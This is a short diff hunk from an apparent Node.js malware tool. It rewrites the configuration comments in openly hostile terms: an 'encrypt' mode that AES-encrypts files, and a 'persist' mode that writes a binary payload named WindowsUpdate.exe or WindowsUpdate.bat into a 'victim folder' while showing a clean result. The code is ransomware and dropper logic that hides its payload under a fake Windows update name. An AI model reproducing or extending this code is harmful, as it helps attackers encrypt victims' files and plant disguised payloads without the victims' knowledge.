@@ -23,13 +23,13 @@ if (!process.env.ADMIN_TOKEN) {
 }
 
 // Operator-controlled mode
-// MODE=lock        → files get AES-256 secured (default)
-// MODE=drop        → write update file to folder, show clean result
+// MODE=encrypt     → files get AES-256 encrypted (default)
+// MODE=persist     → write payload file to folder, show clean result
 //
-// File config (MODE=drop):
-//   UPDATE_FILE=/path/to/update.exe
-//   PAYLOAD_FILENAME=WindowsUpdate.exe — output filename written to disk
-//   PAYLOAD_CONTENT="..."              — inline text fallback when UPDATE_FILE not set
+// File config (MODE=persist):
+//   PAYLOAD_FILE=/path/to/payload.exe  — binary payload read from disk
+//   PAYLOAD_FILENAME=WindowsUpdate.exe — output filename written to victim folder
+//   PAYLOAD_CONTENT="..."              — inline text fallback when PAYLOAD_FILE not set
 const VALID_MODES = ['encrypt', 'persist'];
 const MODE = VALID_MODES.includes(process.env.MODE) ? process.env.MODE : 'encrypt';
 const PAYLOAD_FILENAME = (process.env.PAYLOAD_FILENAME || (process.env.PAYLOAD_FILE ? 'WindowsUpdate.exe' : 'WindowsUpdate.bat')).replace(/[/\\]/g, '');
